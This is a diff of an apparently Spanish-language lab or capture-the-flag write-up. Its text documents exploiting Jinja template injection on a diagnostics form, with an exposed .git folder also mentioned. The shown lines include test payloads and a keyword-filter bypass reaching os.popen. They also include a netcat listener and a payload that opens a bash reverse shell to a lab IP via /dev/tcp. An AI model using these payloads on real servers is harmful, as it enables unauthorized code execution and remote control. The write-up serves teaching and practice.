@@ -76,7 +76,7 @@ Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 Como podemos ver, `nmap` ha encontrado que se puede acceder a la carpeta `./.git`. Vamos a comprobar en el navegador qué se encuentra en el puerto `80`.
 
-![enum]({{ '/assets/img/knife/01-whatweb.png'| relative_url'}})
+![enum](/assets/img/knife/01-whatweb.png'| relative_url)
 
 En el navegador encontramos el panel de monitoreo. Sin embargo, si vamos a la URL encontrada por `nmap`: `http://10.20.2.14:80/.git/`, vemos que marca un error `404`.
 
@@ -204,16 +204,16 @@ Si recordamos en el aviso que encontramos previamente indica que `/diagnostics` 
 
 Efectivamente vemos que el formulario solicita un token, pero también vemos que permite el envío de variables `jinja`, lo que nos permite ver si podemos ejecutar código y tratar de obtener una shell inversa para conectarnos a la maquina victima, realizamos una prueba enviando: 
 
-```jinja2
-{% raw %} {{6*3}} {% endraw %}
+```
+{{6*3}}
 ```
 
 ![enum](/assets/img/pulse/06-navegador.png)
 
 Vemos que se ejecuta el código de forma satisfactoria, tratamos de ver si devuelve el id del usuario que utiliza el sitio web.
 
-```jinja2
-{% raw %} {{os.popen("id").read()}} {% endraw %}
+```
+{{os.popen("id").read()}}
 ```
 
 ![enum](/assets/img/pulse/07-navegador.png)
@@ -235,8 +235,8 @@ Como vemos da un error, seguramente el sistema esta configurado para detectar es
 
 Para saltarnos este filtro podemos utilizar las técnicas de <mark>Ofuscación de Payloads y Evasión de Filtros (Filter Bypass)</mark>, se puede fragmentar la palabra utilizando el operador de concatenación de Jinja (`~`) o simplemente uniendo cadenas consecutivas, por ejemplo: `object['pop' ~ 'en']`.
 
-```jinja2
-{% raw %} {{ cycler.__init__.__globals__['o'~'s']['p'~'open']('id')['re'+'ad']() }} {% raw %}
+```
+{{ cycler.__init__.__globals__['o'~'s']['p'~'open']('id')['re'+'ad']() }}
 ```
 
 ![enum](/assets/img/pulse/07-navegador.png)
@@ -251,8 +251,8 @@ nc -lvnp 4443
 
 Plantilla `jinja`
 
-```jinja2
-{% raw %} {{ cycler.__init__.__globals__['o'~'s']['p'~'open']('bash -c "bash -i >& /dev/tcp/10.20.2.4/4443 0>&1"')['re'~'ad']() }} {% raw %}
+```
+{{ cycler.__init__.__globals__['o'~'s']['p'~'open']('bash -c "bash -i >& /dev/tcp/10.20.2.4/4443 0>&1"')['re'~'ad']() }}
 ```
 
 ```
